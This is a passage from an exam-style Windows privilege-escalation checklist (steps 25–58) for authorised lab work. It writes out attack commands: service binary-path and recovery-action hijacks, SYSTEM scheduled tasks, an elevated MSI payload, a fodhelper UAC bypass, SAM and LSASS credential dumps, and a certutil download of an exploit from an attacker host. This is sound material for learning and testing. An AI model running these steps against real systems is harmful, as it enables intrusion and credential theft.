+sc start <SERVICE_NAME>
+```
+
+<b>Purpose:</b> point a service at your payload or overwrite a writable binary.<br /><b>Prerequisites:</b> <code>SERVICE_CHANGE_CONFIG</code> plus stop/start rights (an elevated shell, or delegated service control); write access to the binary or its directory; a payload the service account can execute.<br /><b>Look for:</b> <code>(F)</code> or <code>(M)</code> for your user on the binary or its directory, or <code>SERVICE_CHANGE_CONFIG</code> rights.<br /><b>Decision:</b> can change the path → point it at your payload. Can only overwrite the file → back it up first. Neither → return to Step 23.<br /><b>Next step:</b> 26<br /><b>Next:</b> audit other services for weak permissions.<br /><b>Common mistake:</b> not restoring the original binary. A broken service can break the box for later steps.<br /><b>Evidence:</b> before/after <code>sc qc</code> and the resulting shell.
+
+### Step 26 — Service permissions audit
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+accesschk.exe /accepteula -uwcqv "Authenticated Users" *
+accesschk.exe /accepteula -uwcqv "Users" *
+```
+
+<b>Purpose:</b> find services that non-administrators can reconfigure, start or stop.<br /><b>Prerequisites:</b> <code>accesschk.exe</code> from Sysinternals; <code>/accepteula</code> is required in non-interactive shells.<br /><b>Look for:</b> <code>SERVICE_ALL_ACCESS</code>, <code>SERVICE_CHANGE_CONFIG</code>, <code>SERVICE_START</code> on a service running as SYSTEM.<br /><b>Decision:</b> <code>CHANGE_CONFIG</code> → Step 29. <code>SERVICE_STOP/START</code> only → combine with a writable binary or recovery action.<br /><b>Next step:</b> 27<br /><b>Next:</b> read the security descriptor directly when accesschk is unavailable.<br /><b>Common mistake:</b> running accesschk without <code>/accepteula</code> and hanging on the EULA prompt.<br /><b>Evidence:</b> the permission line for the service.
+
+### Step 27 — Enumerate service ACLs with sc sdshow
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+sc sdshow <SERVICE_NAME>
+sc qc <SERVICE_NAME>
+```
+
+```powershell
+Get-Acl HKLM:\SYSTEM\CurrentControlSet\Services\<SERVICE_NAME> | Format-List
+```
+
+<b>Purpose:</b> inspect the service security descriptor and the registry key that controls it.<br /><b>Prerequisites:</b> any user can usually read the descriptor; changing it requires the appropriate right.<br /><b>Look for:</b> ACEs granting <code>CC</code> (change config), <code>DC</code> (delete child), <code>WD</code> (write DAC) or <code>WO</code> (write owner) to <code>Users</code> or <code>Authenticated Users</code>.<br /><b>Decision:</b> a non-admin write right exists → use <code>sc config</code>, <code>sc failure</code> or a registry edit. No write right → move on.<br /><b>Next step:</b> 28<br /><b>Next:</b> check the service directory for DLL planting.<br /><b>Common mistake:</b> reading only the service descriptor and not the registry key ACL; both can be weak.<br /><b>Evidence:</b> the <code>sc sdshow</code> output and the interpreted ACE.
+
+### Step 28 — Writable service directory and DLL planting
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+icacls "C:\Program Files\<VENDOR>\<APP>"
+accesschk.exe /accepteula -w "C:\Program Files\<VENDOR>"
+```
+
+```powershell
+Get-ChildItem "C:\Program Files\<VENDOR>" -Recurse -ErrorAction SilentlyContinue |
+  ForEach-Object { icacls $_.FullName }
+```
+
+<b>Purpose:</b> find a privileged service that loads a DLL or executable from a directory your user can write.<br /><b>Prerequisites:</b> write access to the service directory; knowledge of which DLL the service loads (Step 59).<br /><b>Look for:</b> <code>(F)</code>, <code>(M)</code> or <code>(W)</code> for your user on the directory or a missing DLL name.<br /><b>Decision:</b> a writable directory and a missing DLL → place a payload with the expected name. A writable binary → Step 25.<br /><b>Next step:</b> 29<br /><b>Next:</b> repoint the service if you have change-config rights.<br /><b>Common mistake:</b> planting a DLL the service never loads. Confirm the import or the <code>ServiceDll</code> value first.<br /><b>Evidence:</b> the ACL, the expected DLL name and the restart.
+
+### Step 29 — Change the service binary path with sc config
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+sc config <SERVICE_NAME> binpath= "C:\temp\shell.exe"
+sc qc <SERVICE_NAME>
+sc stop <SERVICE_NAME>
+sc start <SERVICE_NAME>
+```
+
+<b>Purpose:</b> repoint a service you can reconfigure at a payload.<br /><b>Prerequisites:</b> <code>SERVICE_CHANGE_CONFIG</code> plus stop/start rights (an elevated shell or delegated service control); a payload the service account can execute.<br /><b>Look for:</b> the new <code>BINARY_PATH_NAME</code> and a successful start.<br /><b>Decision:</b> the service starts → check your listener. It fails → read the service error and verify the payload path and architecture.<br /><b>Next step:</b> 30<br /><b>Next:</b> check the service registry key for an alternative write path.<br /><b>Common mistake:</b> omitting the space after <code>binpath=</code>. <code>sc</code> requires it.<br /><b>Evidence:</b> the before/after config and the resulting shell.
+
+### Step 30 — Service registry key permissions
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+reg query HKLM\SYSTEM\CurrentControlSet\Services\<SERVICE_NAME>
+```
+
+```powershell
+Get-Acl HKLM:\SYSTEM\CurrentControlSet\Services\<SERVICE_NAME> | Format-List
+```
+
+<b>Purpose:</b> find a service registry key that a non-administrator can modify.<br /><b>Prerequisites:</b> read access to the key; write access to change it.<br /><b>Look for:</b> <code>FullControl</code> or <code>SetValue</code> granted to <code>Users</code>/<code>Authenticated Users</code> on a key a privileged service reads.<br /><b>Decision:</b> writable key used by a service → change <code>ImagePath</code> or a configuration value to point at your payload, then restart the service.<br /><b>Next step:</b> 31<br /><b>Next:</b> check the service account and its logon rights.<br /><b>Common mistake:</b> picking a key nobody reads. Find the key the vulnerable service actually consumes.<br /><b>Evidence:</b> the ACL and the value you changed.
+
+### Step 31 — Service account and logon rights
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+sc qc <SERVICE_NAME>
+secedit /export /cfg C:\temp\secpol.cfg
+findstr /i "SeServiceLogonRight SeDenyServiceLogonRight" C:\temp\secpol.cfg
+```
+
+<b>Purpose:</b> understand which account a service runs as and whether its logon rights can be abused.<br /><b>Prerequisites:</b> read access to the service config; <code>secedit /export</code> may require elevation.<br /><b>Look for:</b> a service running as a low-privileged account, or a service account with an unexpected logon right.<br /><b>Decision:</b> a service account with a weak password or excessive rights → credential path. A service running as SYSTEM → focus on the binary and ACL.<br /><b>Next step:</b> 32<br /><b>Next:</b> check the recovery action for a privileged command.<br /><b>Common mistake:</b> assuming a service account is unprivileged because its name looks ordinary.<br /><b>Evidence:</b> the service account and the relevant logon-right lines.
+
+### Step 32 — Service recovery action abuse
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+sc qfailure <SERVICE_NAME>
+sc failure <SERVICE_NAME> reset= 0 actions= run/0/0 command= "C:\temp\shell.exe"
+```
+
+<b>Purpose:</b> abuse a service's failure/recovery command, which can run as SYSTEM.<br /><b>Prerequisites:</b> <code>SERVICE_CHANGE_CONFIG</code> or equivalent rights; the service must be allowed to fail.<br /><b>Look for:</b> an existing recovery command, or the ability to set one.<br /><b>Decision:</b> you can set the command and trigger a failure → the payload runs in the service context. Restore the original configuration afterwards.<br /><b>Next step:</b> 33<br /><b>Next:</b> restart the service or trigger the failure safely.<br /><b>Common mistake:</b> crashing a critical service without a snapshot or a restore plan.<br /><b>Evidence:</b> the original and modified <code>sc qfailure</code> output.
+
+### Step 33 — Restart or trigger the service safely
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+sc stop <SERVICE_NAME>
+sc start <SERVICE_NAME>
+sc query <SERVICE_NAME>
+```
+
+```powershell
+Restart-Service -Name <SERVICE_NAME> -Force
+Get-Service -Name <SERVICE_NAME>
+```
+
+<b>Purpose:</b> activate a service change without breaking the host.<br /><b>Prerequisites:</b> permission to stop/start the service; a revert plan.<br /><b>Look for:</b> <code>STATE : 4 RUNNING</code> and your listener receiving a connection.<br /><b>Decision:</b> the service starts → verify the payload context with <code>whoami</code>. It fails → restore the original config and try another path.<br /><b>Next step:</b> 34<br /><b>Next:</b> move to scheduled tasks and startup programs.<br /><b>Common mistake:</b> restarting a service that other exam tasks depend on without noting the original state.<br /><b>Evidence:</b> the service state before and after.
+
+## Phase 5 — Scheduled tasks and startup
+
+### Step 34 — Enumerate tasks and their files
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+schtasks /query /fo LIST /v
+schtasks /query /fo LIST /v | findstr /i "TaskName Run As"
+```
+
+<b>Purpose:</b> inventory scheduled tasks and identify ones that run privileged actions from writable paths.<br /><b>Prerequisites:</b> any user shell; some task details require elevation.<br /><b>Look for:</b> tasks running as SYSTEM/Administrator that execute a script in a writable location.<br /><b>Decision:</b> writable script → replace it after a backup. Task file writable but not the action → check the task XML permissions.<br /><b>Next step:</b> 35<br /><b>Next:</b> read the action and run-as user for each candidate.<br /><b>Common mistake:</b> assuming all tasks run as SYSTEM. Read the "Run As User" line.<br /><b>Evidence:</b> the task name, action path and run-as user.
+
+### Step 35 — Read task actions and run-as users
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+schtasks /query /tn "<TASK>" /xml
+schtasks /query /tn "<TASK>" /fo LIST /v
+```
+
+```powershell
+Get-ScheduledTask -TaskName "<TASK>" | Select-Object TaskName, Principal, Actions, Triggers
+```
+
+<b>Purpose:</b> inspect the exact executable, arguments, working directory and principal of a task.<br /><b>Prerequisites:</b> read access to the task; some tasks are hidden from non-admin users.<br /><b>Look for:</b> <code>&lt;Command&gt;</code>, <code>&lt;Arguments&gt;</code>, <code>&lt;WorkingDirectory&gt;</code>, <code>&lt;UserId&gt;</code> and <code>&lt;RunLevel&gt;</code>.<br /><b>Decision:</b> a writable command or argument path → modify it. A privileged task with a writable script → Step 36.<br /><b>Next step:</b> 36<br /><b>Next:</b> check the file and directory ACLs.<br /><b>Common mistake:</b> reading only the task name. The action path is the attack surface.<br /><b>Evidence:</b> the task XML and the action path.
+
+### Step 36 — Check task file and directory ACLs
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+icacls "C:\Path\To\TaskScript.ps1"
+accesschk.exe /accepteula -w "C:\Path\To"
+```
+
+<b>Purpose:</b> determine whether the task's action or its working directory is writable.<br /><b>Prerequisites:</b> the action path from Step 35; <code>accesschk</code> for a directory-level view.<br /><b>Look for:</b> <code>(F)</code>, <code>(M)</code> or <code>(W)</code> for your user on the script or directory.<br /><b>Decision:</b> writable script → back it up, replace it, and run the task. Writable directory but fixed script name → check for DLL or config hijacking.<br /><b>Next step:</b> 37<br /><b>Next:</b> create or modify a task only when you have the rights.<br /><b>Common mistake:</b> overwriting a task script without preserving the original content.<br /><b>Evidence:</b> the ACL and the original file hash.
+
+### Step 37 — Create or modify a scheduled task
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+schtasks /create /tn "<TASK>" /tr "C:\temp\shell.exe" /sc once /st 00:00 /ru SYSTEM
+schtasks /run /tn "<TASK>"
+```
+
+<b>Purpose:</b> create a privileged task or trigger a modified one.<br /><b>Prerequisites:</b> local administrator for <code>/ru SYSTEM</code>; a payload path the task can execute.<br /><b>Look for:</b> a successful task creation and a SYSTEM callback.<br /><b>Decision:</b> creation succeeds → run it and verify the token. Creation is denied → you are not admin; return to the ACL path.<br /><b>Next step:</b> 38<br /><b>Next:</b> check startup folders for a lower-friction path.<br /><b>Common mistake:</b> quoting the <code>/tr</code> argument incorrectly. Test the exact command line first.<br /><b>Evidence:</b> the task definition and the resulting shell.
+
+### Step 38 — Startup folders and shortcuts
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+dir "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup"
+dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup"
+icacls "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup"
+```
+
+<b>Purpose:</b> find a startup location that a privileged user or service will execute.<br /><b>Prerequisites:</b> read access to the folders; write access for exploitation.<br /><b>Look for:</b> writable startup folders, shortcuts pointing to writable binaries, or a privileged user's startup folder.<br /><b>Decision:</b> writable startup folder used by an admin → place a payload and wait for logon. No write access → move on.<br /><b>Next step:</b> 39<br /><b>Next:</b> check Run and RunOnce registry keys.<br /><b>Common mistake:</b> dropping a payload in the current user's startup folder when the privileged user is different.<br /><b>Evidence:</b> the folder ACL and the startup item.
+
+### Step 39 — Run and RunOnce registry keys
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
+```
+
+<b>Purpose:</b> enumerate programs that start automatically at logon.<br /><b>Prerequisites:</b> read access to the keys; write access for exploitation.<br /><b>Look for:</b> entries pointing to user-writable paths, missing binaries, or unquoted paths with spaces.<br /><b>Decision:</b> a writable target → replace it or plant the missing binary. A writable key → add an entry if the key ACL allows it.<br /><b>Next step:</b> 40<br /><b>Next:</b> check WMI event subscriptions for a stealthier persistence path.<br /><b>Common mistake:</b> assuming HKLM is the only useful hive. HKCU Run keys execute in the user's context.<br /><b>Evidence:</b> the key, value name and target path.
+
+### Step 40 — WMI event subscriptions
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```powershell
+Get-CimInstance -Namespace root/subscription -ClassName __EventFilter
+Get-CimInstance -Namespace root/subscription -ClassName CommandLineEventConsumer
+Get-CimInstance -Namespace root/subscription -ClassName __FilterToConsumerBinding
+```
+
+<b>Purpose:</b> inspect permanent WMI event consumers, which can run commands on a trigger.<br /><b>Prerequisites:</b> read access to the <code>root/subscription</code> namespace; creating a subscription usually requires administrator rights.<br /><b>Look for:</b> a consumer command pointing to a writable path, or a subscription created by a non-standard account.<br /><b>Decision:</b> a writable consumer target → replace it. A writable namespace → create a subscription only if you have the rights and a cleanup plan.<br /><b>Next step:</b> 41<br /><b>Next:</b> check install policy, which is often faster.<br /><b>Common mistake:</b> creating a subscription you cannot remove. Record the namespace, filter and consumer names.<br /><b>Evidence:</b> the filter, consumer and binding objects.
+
+## Phase 6 — Windows-specific misconfigurations
+
+### Step 41 — AlwaysInstallElevated
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+
+<b>Purpose:</b> check whether Windows Installer is configured to run MSI packages with elevated rights.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> <b>both</b> values <code>0x1</code>.<br /><b>Decision:</b> both set → Step 42. Only one set → not exploitable; move on.<br /><b>Next step:</b> 42<br /><b>Next:</b> build and run the MSI payload.<br /><b>Common mistake:</b> seeing <code>0x1</code> in one hive and declaring victory. The policy requires <b>both</b> HKLM and HKCU.<br /><b>Evidence:</b> both registry outputs.
+
+### Step 42 — MSI payload
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+msiexec /quiet /qn /i C:\temp\shell.msi
+```
+
+<b>Purpose:</b> execute a crafted MSI as SYSTEM when <code>AlwaysInstallElevated</code> is enabled.<br /><b>Prerequisites:</b> both registry values set; an MSI built for the target architecture; a listener.<br /><b>Look for:</b> a SYSTEM shell on your listener.<br /><b>Decision:</b> no callback → check the MSI architecture (x86 vs x64), the listener and the install log. Success → verify with <code>whoami</code>.<br /><b>Next step:</b> 43<br /><b>Next:</b> check UAC if the install policy was not the path.<br /><b>Common mistake:</b> building the MSI on the target with a tool that is not present. Generate it on Kali and transfer it.<br /><b>Evidence:</b> the registry state, the MSI command and the resulting shell.
+
+### Step 43 — Check UAC and integrity level
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+whoami /groups | findstr /i "Mandatory Label"
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v ConsentPromptBehaviorAdmin
+```
+
+<b>Purpose:</b> determine whether an administrator is running with a filtered Medium token and how UAC is configured.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> <code>Medium Mandatory Level</code>, <code>EnableLUA = 1</code>, and the consent prompt behaviour.<br /><b>Decision:</b> Medium + Administrators group → Step 44. High/System → go to the flag. UAC disabled → the token may already be elevated.<br /><b>Next step:</b> 44<br /><b>Next:</b> try a user-context UAC bypass only when the build and policy allow it.<br /><b>Common mistake:</b> confusing "member of Administrators" with "elevated". The integrity label decides.<br /><b>Evidence:</b> the integrity label and UAC registry values.
+
+### Step 44 — UAC bypass with fodhelper or computerdefaults
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Environment Dependent
+
+```shen
+reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /d "" /f
+reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /d "cmd.exe /c C:\temp\shell.exe" /f
+fodhelper.exe
+reg delete HKCU\Software\Classes\ms-settings /f
+```
+
+```shen
+Akagi64.exe 23 C:\temp\shell.exe
+```
+
+<b>Purpose:</b> auto-elevate a Medium-integrity administrator token without a consent prompt on builds vulnerable to a user-context UAC bypass.<br /><b>Prerequisites:</b> membership of <code>Administrators</code>, a Medium token, and a build where the chosen auto-elevating binary still honours the hijacked key. UACME IDs are build-specific.<br /><b>Look for:</b> a new High-integrity process, or <code>whoami /groups</code> showing <code>High Mandatory Level</code>.<br /><b>Decision:</b> the bypass works → verify the token and proceed. It fails → clean up the registry key and use a different path; do not loop through every UACME ID.<br /><b>Next step:</b> 45<br /><b>Next:</b> check impersonation privileges if UAC is not the path.<br /><b>Common mistake:</b> leaving the <code>ms-settings</code> key behind. Delete it after the test.<br /><b>Evidence:</b> the registry key, the binary used and the resulting integrity level.
+
+### Step 45 — SeImpersonate and SeAssignPrimaryToken
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+whoami /priv | findstr /i "Impersonate AssignPrimaryToken"
+```
+
+<b>Purpose:</b> confirm that the token holds an impersonation privilege before choosing a potato-family exploit.<br /><b>Prerequisites:</b> any user shell. The privilege must show <code>Enabled</code>, not merely present.<br /><b>Look for:</b> <code>SeImpersonatePrivilege</code> and/or <code>SeAssignPrimaryTokenPrivilege</code> with <code>Enabled</code>.<br /><b>Decision:</b> enabled → Step 63 to run the potato family against the target build. Not enabled → check backup/restore, ownership and debug privileges instead.<br /><b>Next step:</b> 46<br /><b>Next:</b> if impersonation is unavailable, check backup/restore privileges.<br /><b>Common mistake:</b> seeing the privilege name and assuming it is enabled; the <code>State</code> column is what matters.<br /><b>Evidence:</b> the privilege line and its state.
+
+### Step 46 — SeBackup and SeRestore
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Documented
+
+```shen
+whoami /priv | findstr /i "SeBackup SeRestore"
+robocopy /b C:\Windows\System32\config C:\temp sam system
+reg save HKLM\SAM C:\temp\sam.hive
+reg save HKLM\SYSTEM C:\temp\system.hive
+```
+
+```bash
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+```
+
+<b>Purpose:</b> use backup/restore privileges to read protected registry hives or write protected files.<br /><b>Prerequisites:</b> <code>SeBackupPrivilege</code> or <code>SeRestorePrivilege</code>; a writable destination; <code>impacket</code> on Kali for the offline dump.<br /><b>Look for:</b> hive files you can download, or a successful write to a protected path.<br /><b>Decision:</b> hives obtained → dump hashes offline. Restore-only → use a restore-aware technique to overwrite a privileged file, with a backup plan.<br /><b>Next step:</b> 47<br /><b>Next:</b> check ownership privileges if backup is unavailable.<br /><b>Common mistake:</b> trying <code>reg save</code> without the privilege and assuming the path is blocked. Use <code>robocopy /b</code> or enable the privilege first.<br /><b>Evidence:</b> the privilege line, the hive files and the recovered hashes.
+
+### Step 47 — SeTakeOwnership
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+whoami /priv | findstr /i SeTakeOwnership
+takeown /f "C:\Path\To\File"
+icacls "C:\Path\To\File" /grant <USER>:F
+```
+
+<b>Purpose:</b> take ownership of a protected file, then grant yourself access.<br /><b>Prerequisites:</b> <code>SeTakeOwnershipPrivilege</code>; a target file that matters to a privileged process.<br /><b>Look for:</b> a successful ownership change and a writable file afterwards.<br /><b>Decision:</b> the file is used by a service or scheduled task → replace it after a backup. A file with no privileged consumer → not a path.<br /><b>Next step:</b> 48<br /><b>Next:</b> check debug privilege for credential dumping.<br /><b>Common mistake:</b> taking ownership of a random file. Target the binary or configuration a privileged process actually reads.<br /><b>Evidence:</b> the original owner, the new ACL and the file hash.
+
+### Step 48 — SeDebug
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+whoami /priv | findstr /i SeDebug
+procdump.exe -accepteula -ma lsass.exe C:\temp\lsass.dmp
+```
+
+<b>Purpose:</b> dump LSASS memory to recover credentials from a privileged process.<br /><b>Prerequisites:</b> <code>SeDebugPrivilege</code> enabled; <code>procdump.exe</code> on the target; a destination with enough space.<br /><b>Look for:</b> a completed dump and credential material in the offline parse.<br /><b>Decision:</b> the dump succeeds → parse it on Kali with Step 69. It fails → check AV, the privilege state and the process protection level.<br /><b>Next step:</b> 49<br /><b>Next:</b> if no privilege path works, check the patch level.<br /><b>Common mistake:</b> dumping LSASS on a host with Credential Guard or a protected process and expecting plaintext passwords.<br /><b>Evidence:</b> the privilege line, the dump path and the parsed accounts.
+
+## Phase 7 — Kernel and patch exploitation
+
+### Step 49 — Match build to advisory
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+```
+
+<b>Purpose:</b> reduce the host to the exact build and architecture that an advisory names.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> a build number matching a local privilege-escalation CVE.<br /><b>Decision:</b> a match exists → read the exploit, confirm the architecture, and accept the crash risk. On the exam, prefer a configuration flaw.<br /><b>Next step:</b> 50<br /><b>Next:</b> save the full systeminfo for WES-NG.<br /><b>Common mistake:</b> running MS16-032/MS17-010-style exploits on a patched build and hanging the box.<br /><b>Evidence:</b> build number, exploit name and the reason it applies.
+
+### Step 50 — Collect systeminfo for WES-NG
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+systeminfo > C:\temp\systeminfo.txt
+```
+
+<b>Purpose:</b> capture the full patch and build data in a file you can move to Kali.<br /><b>Prerequisites:</b> a writable directory such as <code>C:\temp</code>.<br /><b>Look for:</b> a complete file with OS name, version, build, hotfixes and architecture.<br /><b>Decision:</b> transfer the file to Kali and run WES-NG. Do not edit the output; the parser expects the raw format.<br /><b>Next step:</b> 51<br /><b>Next:</b> run the offline suggester.<br /><b>Common mistake:</b> copying only the first few lines. WES-NG needs the full output.<br /><b>Evidence:</b> the file path and its hash.
+
+### Step 51 — Run WES-NG against systeminfo
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+wes.py systeminfo.txt
+wes.py --update
+```
+
+<b>Purpose:</b> map the target's patch level to publicly documented privilege-escalation vulnerabilities.<br /><b>Prerequisites:</b> <code>wesng</code> installed on Kali (<code>pipx install wesng</code>) and the <code>systeminfo.txt</code> file.<br /><b>Look for:</b> CVEs with a matching build, architecture and missing hotfix.<br /><b>Decision:</b> a match is a lead, not proof. Read the advisory, find a reliable exploit and confirm the target build before running anything.<br /><b>Next step:</b> 52<br /><b>Next:</b> cross-check with Watson on the host if .NET is available.<br /><b>Common mistake:</b> treating every WES-NG line as exploitable. False positives are common on custom images.<br /><b>Evidence:</b> the WES-NG output and the advisory you chose.
+
+### Step 52 — Check for a known local exploit with Watson
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+Watson.exe
+```
+
+<b>Purpose:</b> enumerate missing patches and candidate local privilege-escalation CVEs on the host.<br /><b>Prerequisites:</b> <code>Watson.exe</code> and .NET Framework 4.0+; run it from a writable directory.<br /><b>Look for:</b> bulletins with a matching build and a public exploit.<br /><b>Decision:</b> a candidate appears → verify the build and the exploit's requirements. Prefer a configuration path if one exists.<br /><b>Next step:</b> 53<br /><b>Next:</b> locate and review the exploit code.<br /><b>Common mistake:</b> running Watson on a host where .NET is missing and assuming there are no missing patches.<br /><b>Evidence:</b> the Watson output and the selected bulletin.
+
+### Step 53 — Find and compile a public exploit
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+searchsploit <KEYWORD>
+x86_64-w64-mingw32-gcc exploit.c -o exploit.exe
+```
+
+<b>Purpose:</b> locate a public exploit and build it for the target architecture.<br /><b>Prerequisites:</b> <code>searchsploit</code>, a cross-compiler such as <code>mingw-w64</code>, and the target architecture from Step 49.<br /><b>Look for:</b> an exploit whose affected build range includes the target and whose prerequisites you can satisfy.<br /><b>Decision:</b> the exploit is a good match → read it, compile it, and test on a snapshot if possible. A poor match → do not run it.<br /><b>Next step:</b> 54<br /><b>Next:</b> transfer and execute with a rollback plan.<br /><b>Common mistake:</b> compiling for x64 when the target is x86, or using an exploit that needs a specific service pack.<br /><b>Evidence:</b> the exploit path, affected versions and compile command.
+
+### Step 54 — Transfer and run the exploit safely
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+certutil -urlcache -split -f http://<KALI_IP>:<HTTP_PORT>/exploit.exe C:\temp\exploit.exe
+C:\temp\exploit.exe
+```
+
+<b>Purpose:</b> deliver and execute the compiled exploit while keeping a recovery path.<br /><b>Prerequisites:</b> a listener or a local payload, a writable directory, and permission to accept a possible reboot or crash.<br /><b>Look for:</b> a SYSTEM shell or a clear error that identifies a missing prerequisite.<br /><b>Decision:</b> the exploit works → verify and record. It crashes or fails → restore the snapshot, note the result, and return to configuration paths.<br /><b>Next step:</b> 55<br /><b>Next:</b> if kernel exploitation is too risky, move to application software.<br /><b>Common mistake:</b> running a kernel exploit on a production-like host without a snapshot. On the exam, a crash can cost the whole box.<br /><b>Evidence:</b> the exploit name, command and result, including failures.
+
+## Phase 8 — Application software
+
+### Step 55 — Inventory installed software and versions
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+wmic product get name,version
+```
+
+```powershell
+Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* |
+  Select-Object DisplayName, DisplayVersion, Publisher
+Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* |
+  Select-Object DisplayName, DisplayVersion, Publisher
+```
+
+<b>Purpose:</b> identify outdated or vulnerable applications that run as a privileged user or service.<br /><b>Prerequisites:</b> any user shell. <code>wmic product</code> is deprecated and can be slow; the registry query is usually faster.<br /><b>Look for:</b> old vendor software, backup agents, remote-management tools and anything with a known local privilege-escalation CVE.<br /><b>Decision:</b> a version matches a public advisory → Step 60. A writable application directory → Step 56.<br /><b>Next step:</b> 56<br /><b>Next:</b> check the application directories for write access.<br /><b>Common mistake:</b> listing only 64-bit uninstall keys and missing 32-bit applications under <code>WOW6432Node</code>.<br /><b>Evidence:</b> the application name, version and vendor.
+
+### Step 56 — Check writable application directories
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+icacls "C:\Program Files\<VENDOR>"
+accesschk.exe /accepteula -w "C:\Program Files"
+```
+
+<b>Purpose:</b> find an application directory that a non-administrator can modify.<br /><b>Prerequisites:</b> read access to the directory; <code>accesschk</code> for a recursive view.<br /><b>Look for:</b> <code>(F)</code>, <code>(M)</code> or <code>(W)</code> for your user on an application directory or a loaded DLL.<br /><b>Decision:</b> a privileged application loads code from a writable directory → Step 57. A writable config file → consider a config-based attack.<br /><b>Next step:</b> 57<br /><b>Next:</b> inspect the DLL search order.<br /><b>Common mistake:</b> assuming <code>C:\Program Files</code> is always protected. Vendor installers often weaken subdirectory ACLs.<br /><b>Evidence:</b> the ACL and the loaded module path.
+
+### Step 57 — DLL search order and hijacking
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+where.exe <BINARY>
+```
+
+```powershell
+Get-ChildItem Env:Path
+Get-Process | Where-Object { $_.Path } | Select-Object ProcessName, Path
+```
+
+<b>Purpose:</b> find a privileged process that loads a DLL from a directory you can write.<br /><b>Prerequisites:</b> Process Monitor or a similar tool to observe <code>NAME NOT FOUND</code> results; write access to a directory in the search order.<br /><b>Look for:</b> missing DLLs loaded from the application directory, the current directory, or a writable PATH entry.<br /><b>Decision:</b> a writable search-order directory and a missing DLL → place a payload with the expected name and restart the process. No write access → move on.<br /><b>Next step:</b> 58<br /><b>Next:</b> check PATH directories for a broader hijack.<br /><b>Common mistake:</b> planting a DLL with the wrong architecture or export table. The process will fail to start.<br /><b>Evidence:</b> the Procmon result, the DLL name and the process path.
+
+### Step 58 — Writable PATH directories
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+reg query "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment" /v Path
+reg query HKCU\Environment /v Path
+```
+
+```powershell
